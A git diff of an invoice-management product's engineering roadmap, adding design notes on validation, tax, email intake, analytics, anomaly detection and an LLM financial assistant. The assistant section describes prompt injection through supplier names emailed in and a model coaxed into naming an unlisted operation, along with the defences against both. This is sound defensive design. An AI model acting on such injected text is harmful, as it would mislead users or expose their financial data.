@@ -13,6 +13,46 @@ appeal. Each step states what it unblocks and how we know it is done.
 
 ---
 
+## Coverage map — the product brief against this roadmap
+
+The brief is the customer-facing statement of intent; this file is the
+engineering plan. They drifted apart, in both directions, and this section is
+how that is kept visible.
+
+| Brief | Roadmap | State |
+|---|---|---|
+| §1 Intelligent invoice management | P1.1, P1.3–P1.6 | Done, except the two rows below |
+| §1 Centralized invoice **inbox** | P2.8 | Done — per-organization address with an allow-list |
+| §1 Automatic **categorization** | P1.9 | Done — keyword and supplier rules, order wins |
+| §1 Configurable validation rules | P1.2 | Done — per-organization required fields and confidence threshold |
+| §1 Source evidence per field | Deferred | Needs layout-aware OCR; cost/vendor decision outstanding |
+| §2 Supplier management | P2.1 | Done |
+| §2 Supplier performance insights | P4.2 | Done — and it grades the buyer too |
+| §2 Bank-detail change alerts | P2.1b | Done — masked audit trail plus email |
+| §3 Purchase orders, goods received, 3-way match | P2.2–P2.4 | Done |
+| §4 Approval workflows | P2.5, P2.5b | Done — orders and invoices |
+| §4 Track pending/approved/overdue/paid | P2.6, P2.5b | Done |
+| §5 Financial dashboard | P4.1, P4.3 | Done — spend analytics and ageing, all in SQL |
+| §5 Anomaly detection | P4.4 | Done — eleven explainable rules, never called fraud |
+| §6 AI financial assistant | P4.5 | Done — picks a report, never touches data, cannot invent a figure |
+| §7 Email-based invoice submission | P2.8 | Done — signed webhook, allow-list, quarantine |
+| §7 Mobile-friendly upload and review | P3.0 | Done — camera capture and a card layout for review |
+| §7 API and webhooks | P1.x | Done |
+| §7 Excel / CSV / JSON export | P1.5 | Done |
+| §7 Accounting software integration | P5.1 | Done as tracked file exports with reconciliation; no live connector |
+| §7 Multi-currency (NGN, USD, GBP) | F2, P2.x | Done — amounts are per-document and never summed across currencies |
+| §7 Configurable tax rules, **Nigerian VAT and WHT** | P2.9 | Done — per-organization rules, withholding at source, remittance tracking |
+
+**Where the roadmap exceeds the brief.** Phase 3 specifies a native mobile
+application with camera capture, push notifications and voice queries. The
+brief asks only for "mobile-friendly document uploading and reviewing" (§7)
+and says nothing about voice. A responsive web experience would satisfy the
+brief at a fraction of the cost, and — unlike a native app — can be verified
+in this repository. P3.0 below is that smaller reading; P3.1–P3.6 remain as
+the larger one, to be chosen deliberately rather than by default.
+
+---
+
 ## Phase 0 — Audit findings (complete)
 
 The audit is done; the findings below drive the ordering of everything that
@@ -256,7 +296,7 @@ any client checking `response.ok` would read as a success. The endpoint
 answers 502 again, with the reason in both `error` and a new `errorMessage`
 field on the payload.
 
-### [~] F5. CI, linting, and a test baseline
+### [x] F5. CI, linting, and a test baseline
 
 Done: `.github/workflows/ci.yml` runs on every push and PR —
 
@@ -296,7 +336,8 @@ worker pool, caches, file location and OneDrive. Likely a filesystem or
 security-software interaction with that path. CI runs on Linux and is
 unaffected.
 
-**Also still to do:** eslint (not yet configured).
+Eslint is configured (`frontend/eslint.config.js`) and CI runs it via
+`npm run lint`, so this is now complete. The suite stands at 959 tests.
 
 ---
 
@@ -339,18 +380,50 @@ normalize, storage, API and CSV.
 belongs with the P1.2 validation engine), no OpenAI client timeout or retry, and
 `purchase_order_reference` is not yet a denormalized column for matching.
 
-### [ ] P1.2 Validation engine
+### [x] P1.2 Validation engine
 
-Required-field checks (configurable per organization); financial checks
-(line items → subtotal → tax → total, discounts, outstanding balance); date
-checks (missing, malformed, due-before-invoice, suspiciously old); supplier
-checks (missing, unknown, inconsistent naming, tax ID format).
+Done. The checks themselves — financial (line items → subtotal → tax →
+total), date (missing, malformed, due-before-invoice, suspiciously old),
+supplier, currency and confidence — have been in `validation.py` since F2,
+each issue carrying a code, a severity and a human-readable explanation, and
+the status ladder (`valid` / `valid_with_warnings` / `requires_review` /
+`invalid`) taking the worst severity found.
 
-Status: `valid` / `valid_with_warnings` / `requires_review` / `invalid`, each
-warning carrying a specific human-readable explanation. **Validation never
-mutates extracted figures.**
+What was missing was the **configurable per organization** half, which is now
+`validation_settings` (migration `e8b247f1d903`),
+`routes/validation_routes.py`, `validation.settings_for` /
+`required_for` / `threshold_for` / `validate_for_organization`, and a card on
+the settings screen. 21 tests in `tests/test_validation_settings.py`.
 
-*Depends on F2.*
+**Decisions worth keeping.**
+
+* *NULL is not the same as empty, and the distinction is load-bearing.* A NULL
+  `required_fields` means "use the product defaults"; an empty string means
+  "require nothing". An organization that deliberately requires nothing has
+  made a choice, and a reader that collapsed the two would silently restore
+  the defaults on the next read and start flagging every invoice again. Same
+  reasoning for the confidence threshold, which also lets the default change
+  in a release without rewriting every row that never customized it.
+* *The requireable fields are a closed list.* A client cannot require a field
+  no document carries, because that would make every invoice invalid and look
+  like a bug in extraction rather than a setting somebody chose. An unknown
+  name is dropped rather than rejected, so a newer client cannot break the
+  screen.
+* *The confidence threshold is bounded to (0, 1) exclusive.* Zero would mean
+  nothing is ever low-confidence and one would mean everything is — both make
+  the check pointless while looking like it works.
+* *Not behind the payables capability*, unlike most of Phase 2. Validation
+  applies to every extraction on every plan, and making the free plan's
+  definition of a valid invoice unconfigurable would gate the thing the
+  product does rather than the thing it sells.
+* *Readable by anybody who can read documents, changeable only by an
+  administrator.* Somebody asking "why is this flagged?" deserves to see the
+  rule that flagged it; deciding what the whole organization must stop and
+  look at is a different call.
+* **Validation still never mutates extracted figures** — these settings decide
+  what gets reported, not what gets written, and there is a test holding that
+  line. Because the verdict is recomputed on read, changing the rules changes
+  what an already-stored document reports without re-extracting it.
 
 ### [x] P1.3 Duplicate detection
 
@@ -579,6 +652,65 @@ upload, real empty states, contextual guidance.
 **Phase 1 acceptance:** a user uploads an invoice, gets structured data, reviews
 it against the original, corrects errors, sees validation results, is warned
 about duplicates, and can track processing history.
+
+---
+
+### [x] P1.9 Automatic categorization
+
+Done. `categorization.py`, `routes/category_routes.py`, the `category_rules`
+table and three columns on `extractions` (migration `c3f8a7b25e14`),
+`components/dashboard/CategoryRules.jsx` on the settings screen, and a step in
+`extraction_jobs`. 37 tests in `tests/test_categorization.py`.
+
+**Precedence, which is the whole design:** order > manual > rule > nothing.
+
+* *The purchase order outranks everything.* Procurement decided what kind of
+  spend it was committing to; the invoice is only the supplier's account of
+  that commitment, so a keyword disagreeing with the order is the keyword
+  being wrong. Categorization therefore runs AFTER matching in the extraction
+  pipeline, because the match has to exist before it can be read.
+* *A person outranks a rule*, and clearing a manual category resets the source
+  so the rules may try again — otherwise clearing a field would permanently
+  opt an invoice out of categorization, which is not what anybody means by
+  clearing a field.
+* *One rule applies*, the highest-priority active match, as with approval and
+  tax rules. Combining matches would produce a category nobody can explain,
+  and this one routes approvals.
+* *`category_source` always records which of the three it was.* A category a
+  keyword guessed and a category a person chose must never look the same to
+  somebody deciding whether to trust the routing it caused.
+
+**Rules rather than a model, for a specific reason.** The category is not
+decoration: an approval rule can route on it (P2.5), a withholding rule can
+match on it (P2.9), and the spend reports group by it (P4.1). A mis-categorized
+invoice is an invoice sent to the wrong approver or deducted at the wrong rate.
+A suggestion pass over what the rules miss remains reasonable, but it has to
+arrive as a suggestion a person confirms — an uncategorized invoice is visibly
+uncategorized, while a confidently wrong category is invisible until it has
+routed an approval to the wrong desk.
+
+**Other decisions worth keeping.**
+
+* *A rule that would match everything cannot be written.* No conditions at
+  all, or a one-character keyword, is refused with a message naming the field.
+  A rule that categorizes every invoice while looking like it categorizes
+  something is worse than no rule.
+* *Coverage is shown next to the rules.* It is the number that says whether the
+  feature is doing anything, and showing rules without it lets somebody write
+  five and believe the problem is solved.
+* *"Apply to existing invoices" exists* because rules get written after the
+  invoices arrive — an organization sets up its mappings once it has seen what
+  it buys — and without it they would only affect future uploads.
+* *Keywords match the vendor name and the line descriptions, not the whole
+  payload.* Otherwise a keyword like "lagos" in an address would silently
+  categorize spend, and an address is not what something was bought for.
+* `analytics.spend_by_dimension("category")` now reads the invoice's own
+  column instead of reaching through the match to the order. Left as it was,
+  it would have UNDER-reported from the day this shipped: every invoice a
+  keyword rule categorized without an order would have fallen into
+  "unassigned".
+
+*Fed P2.5 routing and P4.1 reporting, as planned.*
 
 ---
 
@@ -1016,6 +1148,201 @@ capability is lost revenue.
 
   36 tests.
 
+- **[x] P2.1b Supplier bank-detail change alerts** — the brief asks to be
+  notified when a supplier's bank details change (§2). Built as
+  `bank_alerts.py`, the `supplier_bank_changes` table (migration
+  `a1c5e83f02b7`), three endpoints on the supplier blueprint,
+  `emails.send_bank_details_changed`, and
+  `components/dashboard/BankChangeLog.jsx` (a history under the payment-details
+  card, and an organization-wide banner on the supplier list). 25 tests in
+  `tests/test_bank_alerts.py`.
+
+  **Decisions worth keeping.**
+
+  * *The record holds masked values, never the details.* `•••• 6789` is enough
+    for a human to say "that is not the account we have always paid" and
+    useless to anybody else. An audit table of every account number a supplier
+    has ever had would be a second copy of the most valuable data in the
+    product, in a table nobody put a permission on — so there is a test
+    asserting the account number never appears in it, specifically to stop a
+    later "make the audit trail more useful" change from creating one. The
+    account *name* is shown in full, because "Acme Supplies Ltd" becoming
+    "A Supplies Ltd" is the attack and masking it would hide the signal.
+  * *Writing this closed a gap I had not expected.* `_fill_blanks` refuses to
+    **change** bank details from a scan, which is the dangerous case — but it
+    does **fill** them when the supplier record has none, and so does the
+    create path. Those details were being established by a document with
+    nobody choosing them and nobody told. That is arguably the alert that
+    matters most, so it now raises one, attributed to the document rather than
+    to a person (`source = "document"`, `changed_by_user_id` NULL) with
+    different wording in the email: confirm these before paying anything.
+  * *The alert is recorded in the transaction and sent after it.* A send is
+    slow and can fail, and neither should be able to undo a change the user
+    already made — so the row is written with the change, and
+    `notify_pending` sweeps unsent rows afterwards. That is also what makes a
+    provider outage delay the alert rather than lose it, and what lets the
+    extraction worker notify without owning the transaction. Both callers use
+    the one path.
+  * *Told to the people who can see payment details*, derived from the
+    permission rather than a list of role names, so changing who may see bank
+    details changes who hears they moved. The person who made the change is
+    not emailed about it: self-notification is noise, and noise is what makes
+    people filter the alert that matters.
+  * *Acknowledged, never dismissed*, with a name on it, and the history
+    survives acknowledgement — "these details have changed four times this
+    year" is a more interesting fact than any one of the four.
+- **[x] P2.5b Approval workflows for invoices** — migration `2c03d209719a`,
+  `routes/approval_routes.py` (invoice routing), `components/dashboard/
+  InvoiceApproval.jsx`. Closes the gap between what brief §4 asked for
+  ("Invoice Approval and Payment Control") and what P2.5 delivered, which was
+  approvals for purchase orders.
+
+  **Submitting is deliberate, not automatic.** Most documents a business
+  processes need nobody's signature, and a queue that fills with every
+  scanned receipt is a queue people stop reading. An invoice enters a
+  workflow when somebody sends it, and only where a rule actually matches it.
+
+  **An invoice inherits its order's department, cost centre and project.** It
+  carries none of its own, and the department that committed the spend is the
+  one that should authorize paying for it — the invoice is only the
+  supplier's account of that commitment.
+
+  **Matching gates approval.** An invoice whose figures disagree with its
+  purchase order cannot be submitted: sending it would ask an approver to
+  authorize a payment the system has already said must not be made. There is
+  exactly one way to accept that disagreement — P2.3's override, itself gated
+  on `approvals:act` — and a second route to the same outcome would be a way
+  around a control rather than a shortcut through it. Accepting the
+  discrepancy unblocks submission.
+
+  **Paying an unapproved invoice is warned about, never refused.** The same
+  reasoning as an overpayment: this product records what already happened at
+  a bank, and a ledger that refuses to agree with the statement is useless
+  for exactly the transactions that most need explaining — and would make
+  P2.7 reconciliation impossible for them. The warning distinguishes never
+  submitted, still pending, and outright rejected, because those are three
+  different conversations. An invoice no rule covers is not warned about at
+  all: warning there would train people to ignore the warning that matters.
+
+  `Extraction.approval_state` is a cache with one writer
+  (`refresh_invoice_state`), like `payment_state` before it. NULL means
+  nobody submitted it, which is deliberately distinct from approved — an
+  invoice nobody looked at and an invoice somebody signed must never look the
+  same in a list of things that may be paid.
+
+  28 tests.
+- **[x] P2.8 Email invoice intake** — `email_intake.py`,
+  `routes/inbound_routes.py`, three tables (migration `d5a91c3b7e68`),
+  `pages/Inbox.jsx`, and two settings in `config.py`. 34 tests in
+  `tests/test_email_intake.py`.
+
+  **This is the only endpoint in the product that accepts work from outside
+  the authenticated application**, which shaped every decision in it.
+
+  * *It does not exist without a signing secret.* An unconfigured
+    `INBOUND_EMAIL_SECRET` makes the route return 404, not 503 — an
+    unauthenticated endpoint that creates documents must not be open because
+    somebody forgot to set a variable, and "not configured" tells an
+    unauthenticated caller something about the deployment.
+  * *The signature is checked in constant time over the RAW body*, before the
+    payload is looked at. Verifying a re-serialized payload compares against
+    something the sender never signed, and the difference is a space after a
+    colon.
+  * *The address is unguessable AND the allow-list is the real control.* A
+    random token means knowing a company exists does not tell you where to
+    push documents into its books. But the address will leak — it gets
+    forwarded, put in signatures, pasted into supplier portals — so the
+    allow-list is what makes a leak cost a held message rather than an open
+    upload endpoint. Both, not either. Rotation issues a new address and the
+    old one stops routing immediately, which is the only thing that makes a
+    leak fixable.
+  * *A refused message returns 200 with a recorded outcome.* Delivery is
+    at-least-once and providers retry on 5xx; retrying a message that was
+    correctly refused achieves nothing but a growing queue at their end. A
+    genuine fault still returns 500, so a message we failed to handle is
+    retried while one we declined is not.
+  * *Acceptance is idempotent on the provider's message id*, which is unique
+    in the table. A duplicate set of invoices is a duplicate payment waiting
+    to happen.
+  * *Every message is recorded, refused ones included.* A rejected message
+    that leaves no trace is indistinguishable from one that never arrived, and
+    "we emailed it to you" is the most common thing a supplier says. The
+    quarantine screen is the answer to that sentence.
+  * *It is the same pipeline.* An accepted attachment becomes an `Extraction`
+    on F4's queue exactly as an upload does — one per attachment, because a
+    supplier emailing three invoices has sent three invoices and combining
+    them would make one record that can only be approved or paid as a unit.
+  * *The plan allowance still applies*, or an inbox is something to point a
+    mailing list at. Over the allowance the message is HELD rather than
+    refused: it is a real invoice from an allowed supplier and they will want
+    it once the allowance resets, which is not true of anything else in
+    quarantine.
+  * *Releasing is honest about what it cannot do.* Attachments are never
+    stored, so releasing a held message allows the sender and records who
+    decided — it does not resurrect the documents, and both the API response
+    and the screen say to ask the supplier to resend rather than leaving
+    somebody waiting for invoices that will never appear.
+
+  Default intake is **off**, and reading the settings screen creates the
+  address without opening the inbox.
+- **[x] P2.9 Tax rules: VAT and withholding tax** — the brief asks for
+  configurable tax rules including Nigerian VAT and withholding-tax workflows
+  (§7). Built as `tax.py`, `routes/tax_routes.py`, the `tax_settings` and
+  `tax_rules` tables, eight columns on `extractions`, three on `suppliers`,
+  `pages/Tax.jsx` and `components/dashboard/InvoiceTax.jsx`. Migration
+  `7b41ca0e92d5`. 48 tests in `tests/test_tax.py`.
+
+  **What it changed in P2.6.** Nigerian WHT is deducted *at source*: the buyer
+  pays the supplier less than the invoice total and remits the difference. That
+  broke an assumption running through payment tracking — that a settled invoice
+  means `amount_paid >= total`. An invoice with 5% withheld is fully settled at
+  95% paid, and before this the product would have shown it as permanently
+  part-paid and gone on chasing a balance the supplier is never owed.
+  `payments.settled()` is now `amount_paid + withholding_amount`, and
+  `payment_state`, `outstanding` and the SQL in `payables_summary` all read it.
+  The last of those is a separate code path and is where a change like this
+  usually gets half-made, so it has its own test.
+
+  **Decisions worth keeping.**
+
+  * *Rules suggest; a person decides.* Nothing is withheld automatically. The
+    rate depends on facts the invoice does not carry — the kind of supply,
+    whether the supplier is a company or an individual, whether they hold an
+    exemption — and a wrong deduction underpays a supplier who then has to be
+    paid again and argued with. `GET` proposes, `POST` records a choice, and
+    sending no rate is refused rather than taken as "use the suggestion":
+    a client that forgot the field and somebody accepting the proposal look
+    identical over the wire.
+  * *VAT is checked, never recalculated.* The VAT on a purchase invoice is the
+    supplier's assertion and their liability. Recomputing it would disagree
+    with the document for legitimate reasons — exempt lines, zero-rated goods,
+    an unregistered supplier — and then we would have to pick which to believe.
+    The tolerance is deliberately loose, because a supplier rounding VAT per
+    line differs from the same rate on the total and flagging that every time
+    teaches people to ignore the check that catches a real error.
+  * *The base excludes VAT by default.* Withholding applies to the value of the
+    supply; the VAT on top is the revenue authority's money passing through the
+    supplier, so withholding on the gross deducts tax on tax. Configurable,
+    because jurisdictions differ.
+  * *Deducting settles the supplier; remitting settles us.* Two obligations to
+    two parties, tracked separately. Conflating them is how a business
+    discovers during an audit that it deducted tax it never paid over, so the
+    remittance list is deadline-aged and a remitted deduction can no longer be
+    edited — that correction belongs in the next return.
+  * *Nothing is hardcoded as law.* Nigeria's withholding rates changed while
+    this was being built. Rates live in a per-organization table an
+    administrator fills in, the UI offers 7.5% as a *suggestion* for VAT rather
+    than a default, and the screen says outright that these are not a claim
+    about what the law requires. A hardcoded rate would make the software wrong
+    on a date nobody chose.
+  * *Rules are deactivated, never deleted*, because invoices point at the rule
+    they were withheld under and an audit asks why.
+  * `approvals.invoice_facts` was moved out of `routes/approval_routes.py`:
+    two unrelated subsystems now ask an invoice the same question (who must
+    approve it, what tax to withhold from it), and two copies of that
+    inheritance rule would have answered differently the first time either was
+    edited.
+
 **Phase 2 acceptance — met.** A business can run invoice → approval → payment
 recording and reconcile against an imported bank statement, through the
 product rather than through the API. The screens are
@@ -1047,6 +1374,42 @@ matters more than code reuse. Decide at the time, not now.
 Mobile consumes the **same APIs and business rules** — no financial logic is
 reimplemented client-side.
 
+- **[x] P3.0 Mobile-friendly web** — what the brief actually asks for (§7:
+  "mobile-friendly document uploading and reviewing"). **Taken instead of
+  P3.1–P3.6**, deliberately: they are a different product, the brief only
+  requires this one, and every part of this is verifiable in this repository.
+
+  **Uploading.** Camera capture on both uploaders — the dashboard workspace
+  and the landing page's try-it-free. A separate hidden input carries
+  `capture="environment"` rather than putting the attribute on the dropzone's
+  own input, so "Choose file" still reaches the gallery and the file manager;
+  putting it on the shared input would have taken the gallery away from
+  everybody to give the camera to phones. The button appears on a coarse
+  pointer rather than a matched user agent, because UA sniffing is wrong about
+  tablets every few years. On a phone the landing page's heading changes to
+  "Photograph an invoice", which is the thing a visitor holding a paper
+  invoice can actually do.
+
+  **Reviewing.** The history list — the screen the brief means by "reviewing"
+  — was a 680px eight-column table in a horizontal scroller, which on a phone
+  shows the vendor and hides the total, the status and every action. It now
+  renders as one card per document below `md`, with the total and status where
+  a thumb reaches and 40px controls instead of 32px. Both layouts are built
+  from the same extracted pieces (`DocIdentity`, `StatusBadge`, `Checks`,
+  `RowActions`) rather than two copies of the row: an eight-column table and a
+  stacked card showing the same data is exactly where two renderings drift,
+  because nobody reviews both on one screen.
+
+  **What was already fine**, checked rather than assumed: the extraction
+  review screen's split is `xl:grid-cols-2`, so it has always stacked on a
+  phone — the roadmap's claim about it was stale. Approvals, payables and
+  reconciliation were built card-first and contain no tables at all.
+
+  **What was deliberately left.** The purchase-order line editor and the
+  matching and reconciliation grids are still wide tables in scrollers.
+  Editing twelve order lines or reconciling a bank statement is desk work; the
+  brief asks for uploading and reviewing on a phone, and rebuilding those as
+  card stacks would be effort spent on a workflow nobody will do standing up.
 - **[ ] P3.1** Auth, registration, password reset, email verification, session
   and secure token handling, and organization switching that is strictly scoped.
 - **[ ] P3.2** Camera and gallery capture, multi-page scanning, crop and rotate,
@@ -1065,32 +1428,318 @@ reimplemented client-side.
 
 ## Phase 4 — Financial intelligence
 
-- **[ ] P4.1 Spending analytics** — totals by period, supplier, category,
+- **[x] P4.1 Spending analytics** — totals by period, supplier, category,
   department, project and currency; tax spend; outstanding liabilities;
   interactive charts and filters. **All figures computed in SQL, never by an LLM.**
-- **[ ] P4.2 Supplier performance** — purchase totals, average invoice,
-  frequency, payment history, late submissions, price variation, outstanding
-  balances and disputes; flag unusual price movements and recurring
-  discrepancies.
-- **[ ] P4.3 Outstanding payment intelligence** — an AP dashboard with unpaid,
-  overdue, due within 7 and 30 days, supplier balances, and aging buckets
-  (current, 1–30, 31–60, 61–90, 90+), each drilling down to the underlying
-  invoices.
-- **[ ] P4.4 Anomaly detection** — explainable rules first (duplicates, unusual
-  amounts, sudden price rises, repeated invoice numbers, odd payment patterns,
-  supplier bank-detail changes, out-of-pattern spend, over-PO invoices,
-  suspicious tax), with statistical methods only once there is history. Labels
-  are "unusual activity" / "requires investigation" / "potential duplicate" /
-  "financial discrepancy" — **never "fraudulent"** — each with its supporting
-  evidence.
-- **[ ] P4.5 AI financial assistant** — natural-language queries over the
-  organization's data. The LLM **never gets database access**: authenticate →
-  resolve organization → check permissions → interpret the question → map it to
-  an approved parameterized query or predefined analytical operation → execute
-  tenant-scoped → retrieve rows → have the LLM explain the result. Deterministic
-  figures, with links to source records. Conversation context never widens
-  permissions.
+  Built as `analytics.py`, `routes/analytics_routes.py`, `pages/Insights.jsx`
+  and `components/dashboard/Charts.jsx`. 26 tests in `tests/test_analytics.py`,
+  shared with P4.3.
 
+  **It needed a schema change.** "How much tax did we pay last quarter" could
+  not be answered in SQL at all, because the subtotal and the VAT lived inside
+  each document's JSON payload and only the headline total was a column. So
+  `extractions.subtotal` and `extractions.tax_total` were added and
+  `apply_headline_fields` now writes them, with migration `9d6f2ab7c418`
+  backfilling existing rows from their payloads — tolerantly, because a
+  migration that raises halfway through leaves a database nobody can reason
+  about, so an unreadable payload is skipped and the columns stay NULL, which
+  is what they mean. Verified against seeded rows in all five shapes: decimal
+  strings, legacy JSON numbers, neither figure present, an unreadable payload,
+  and a statement (which must stay NULL — a closing balance is not a supply).
+  `tax.document_figures` prefers the columns and still falls back to the
+  payload, so nothing regressed for rows the backfill skipped.
+
+  **Decisions worth keeping.**
+
+  * *No model touches a number here.* There is a test asserting the module
+    imports nothing from the extraction path, in the same spirit as the one
+    asserting `payments` cannot move money. A plausible-looking wrong total on
+    a finance screen is worse than no screen, because somebody acts on it.
+  * *Unassigned spend is shown, not hidden.* An invoice with no supplier, no
+    matched order or an unreadable date gets its own row. Dropping it would
+    make the breakdowns disagree with the monthly total, and a report that
+    does not add up is one nobody believes again.
+  * *Dates are strings and the comparisons respect that.* `invoice_date` and
+    `due_date` hold what the document said. Rather than parse them in SQL —
+    which differs by dialect — the boundaries are rendered as ISO strings in
+    Python and compared lexically, which is exact for ISO dates and matches
+    nothing else, so a junk date is excluded rather than guessed at.
+  * *Spend is keyed on the invoice date, not the upload date*, because the
+    question is when the spend happened.
+  * *Receipts are not spend.* A receipt is usually money already gone, not a
+    liability, and counting both double-counts anything that arrives as both.
+- **[x] P4.2 Supplier performance** — `supplier_performance.py`,
+  `routes/performance_routes.py`,
+  `components/dashboard/SupplierScorecard.jsx` on the supplier page, and a
+  league table on the insights screen. 32 tests in
+  `tests/test_supplier_performance.py`.
+
+  **Decisions worth keeping.**
+
+  * *The scorecard grades us too, deliberately.* Days-to-pay is measured from
+    our own due date to the date the settling payment actually left, and
+    reported in the same card as the supplier's figures - with a note that
+    says "this one is about us, not them" when we are late more often than
+    not. A supplier scorecard that only grades the supplier is a document for
+    winning arguments rather than for running a relationship.
+  * *Every figure carries its sample size.* "Average invoice 2.4m" out of
+    three documents is a different claim from the same number out of two
+    hundred, and a scorecard that hides that invites a decision the data
+    cannot support.
+  * *Price movements describe, never conclude.* The row names the first price,
+    the last price, the range and how many invoices they came from. A unit
+    price that doubled may be a currency move, a different grade of the same
+    item, or a smaller order losing its discount - and a test asserts the note
+    contains no accusation. Descriptions go through `po_matching.normalize_item`
+    so "Steel Rod 12mm" and "steel rod 12MM" are one item rather than two
+    trends nobody can see.
+  * *Three sightings before a trend, ten percent before a mention.* Two data
+    points are not a direction.
+  * *Price history is read from the stored documents, so it runs for one
+    supplier at a time and never for the league table.* Line items have never
+    been columns; reading a hundred suppliers' payloads to render a list would
+    be the slowest page in the product.
+  * *An overridden discrepancy still counts as a discrepancy here*, unlike on
+    the anomaly screen: somebody accepting a difference in writing settles
+    whether to pay it, not whether the invoice was right.
+- **[x] P4.3 Outstanding payment intelligence** — an AP dashboard with unpaid,
+  overdue, due within 7 and 30 days, supplier balances, and aging buckets
+  (current, 1–30, 31–60, 61–90, 90+). Shipped with P4.1 as one screen:
+  `/dashboard/insights`.
+
+  **Decisions worth keeping.**
+
+  * *Outstanding means outstanding to the supplier* — `total - amount_paid -
+    withholding_amount`, matching `payments.outstanding`. A report that
+    disagreed with the ledger on the next screen would discredit both.
+  * *An invoice with no due date, or an unparseable one, is current rather
+    than ancient.* Putting it in the oldest band would invent a problem. The
+    same decision `payments.refresh_overdue` makes when it cannot parse one.
+  * *What is falling due is kept apart from what is already late*, because
+    merging them hides whichever is smaller.
+  * *Counts span currencies; amounts never do.* The headline tiles are counts
+    for exactly that reason, and every amount is grouped per currency — which
+    is also why the monthly chart is drawn once per currency as small
+    multiples rather than once with two y-axes.
+  * The charts are hand-built (`Charts.jsx`): three bar shapes and a stat tile
+    is the whole requirement, and a charting library would have been the
+    largest thing in the bundle. Fixed mark specs, a validated single-hue
+    ordered ramp for the ageing bands — run against the dark surface, and
+    brightest at the worst band, because on a dark surface a darker step
+    recedes — and every chart has a table twin, so no value is reachable only
+    by hovering a coloured rectangle.
+- **[x] P4.4 Anomaly detection** — eleven explainable rules in `anomalies.py`,
+  `routes/anomaly_routes.py`, the `anomaly_reviews` table (migration
+  `b7e4d190c5a3`) and `pages/Anomalies.jsx` ("Worth a look" in the sidebar).
+  39 tests in `tests/test_anomalies.py`.
+
+  The rules: duplicate documents (reads P1.3's verdicts), repeated invoice
+  numbers from one supplier, invoices whose figures disagree with their order
+  (reads P2.3's cached verdict), unacknowledged payment-detail changes (P2.1b),
+  amounts far outside a supplier's own history, future-dated invoices, money
+  paid against a pending or rejected invoice, overpayments, VAT at an
+  unexpected rate, withheld tax past its remittance deadline, and invoices
+  long overdue with nothing recorded against them.
+
+  **Decisions worth keeping.**
+
+  * *Never the word fraud.* The four labels are fixed at the ones the brief
+    specifies, and there are two tests: one scanning every message the rules
+    produce over seeded data, one scanning the source. This is the whole
+    ethical weight of the feature. The product sees that an invoice is three
+    times the size of its predecessors; it does not know that anybody did
+    anything wrong, and saying so would be defamatory about a real supplier
+    and a real employee on the strength of an outlier. The page is titled
+    "Things worth a look" and the button is "Explain this".
+  * *Rules, not a model, and a test asserting so.* Every finding is a query
+    somebody can read, argue with and prove wrong. That is not a limitation to
+    lift later: the output is an accusation about a person's work, and "the
+    computer flagged it" is not something anybody can respond to.
+  * *Each finding carries its own arithmetic.* The outlier rule reports the
+    supplier's average and the multiple, not a score. A median absolute
+    deviation would be more defensible statistically and completely opaque to
+    the person being asked to justify the invoice — who can argue with an
+    average.
+  * *Statistics only where there is history.* No outlier is claimed below five
+    prior invoices, or below a floor value: three times the average of a stack
+    of taxi receipts is still a taxi receipt. Each currency is compared against
+    its own history. Several tests assert the ABSENCE of a finding, which
+    matters as much as the positive cases — a net that flags everything is one
+    people close.
+  * *Findings computed, reviews stored.* The same discipline as `po_matching`:
+    a stored anomaly would go on asserting something that had stopped being
+    true. A review is the opposite — a human act at a point in time — so it is
+    the only thing with a table, it requires a written reason, and it can be
+    reopened, because a review can be wrong and a control nobody can reopen is
+    one people route around.
+  * *An accepted discrepancy is the system working, not an anomaly.* An
+    override under P2.3 already carries a name and a reason, so it is excluded
+    rather than re-raised here.
+  * *One broken rule costs its own finding, not the page.* A safety net that
+    disappears when one strand breaks is worse than one with a hole in it.
+- **[x] P4.5 AI financial assistant** — `assistant.py` (the catalogue, the
+  validation and the orchestration, all deterministic), `assistant_llm.py` (the
+  only two places a model is touched), `routes/assistant_routes.py`, the
+  `assistant_queries` audit table (migration `f2c6d8a41b05`) and
+  `pages/Assistant.jsx` ("Ask" in the sidebar). Eleven operations, each a thin
+  wrapper over an engine that already existed (`analytics`, `anomalies`,
+  `supplier_performance`, `payments`), so the assistant introduces no new
+  arithmetic.
+
+  **The model does exactly two things and is given nothing it could misuse.**
+  It *chooses* one operation from the catalogue, seeing only the question and
+  the names of the operations — never a row, a supplier, an amount or an id —
+  and it *words* a result that was already computed, seeing only the columns
+  that are on the screen. Everything in between is ordinary code.
+
+  **Decisions worth keeping.**
+
+  * *The model's output is untrusted input.* The operation it names and the
+    parameters it supplies are validated like a stranger's: the operation must
+    exist, parameters must fit their declared type and range, and anything
+    undeclared is dropped. A model persuaded to name `dump_database` gets the
+    same answer as one that said "none", because there is nothing to run.
+  * *Out-of-range values are refused, not clamped.* Quietly turning "the last
+    100 months" into 36 answers a different question than the one asked and
+    presents it as if it were.
+  * *It is not a way round a permission.* Each operation needs the permission
+    of the screen that shows the same figures, checked against what was chosen
+    THIS turn — in addition to the model's menu being filtered to what the
+    person may run. The second check is the one that does not depend on the
+    model having respected the first. Holding `ai:query` lets you ask; it does
+    not let you see more. History is only ever prior question text (anything
+    else is dropped), and was never consulted for permissions in the first
+    place.
+  * *A narrative cannot invent a figure.* Every number in the model's wording
+    must already appear in the result, or it is discarded and a summary built
+    by the server is shown instead. A rounded "about 1.2 million" fails this
+    deliberately: the safe failure is a plainer sentence, not a plausible wrong
+    number. Wording containing a link or an address is discarded too — supplier
+    names are third-party text anybody can email in, so an injected URL is the
+    realistic attack. The worst a hostile vendor name can do is make a sentence
+    worse, and then it is thrown away.
+  * *No operation can return payment details, by construction rather than by
+    permission.* Even an owner cannot use the assistant to read them. A test
+    populates a supplier with an account number and bank name, runs EVERY
+    operation, and scans the output and the model's view of it.
+  * *The suggested questions bypass the model entirely* (`/run`). They are free,
+    instant, have no injection surface, and are why the assistant is useful
+    with no API key configured. Free text then needs a key; everything else
+    does not.
+  * *Cost control is per organization, not per IP.* Each typed question is two
+    model calls, so there is a rate limit AND a daily cap per organization — a
+    per-IP limit does nothing about one organization with many users. Direct
+    runs are not counted, so the suggestions keep working after the cap.
+  * *Ambiguity is asked about, never guessed.* "Acme" matching two suppliers
+    returns the two names as buttons that re-run the same operation; answering
+    for the wrong supplier is worse than asking.
+  * *Everything asked is recorded, results are not.* Who, what, which operation
+    with which VALIDATED parameters, and whether the model's wording was
+    accepted. `narrative_rejected` is the feature's own health metric — a high
+    rate means the prompt needs work.
+
+  Found by the tests: `clean_history` capped to the last four raw items before
+  filtering, so a junk entry could push a real earlier question out of the
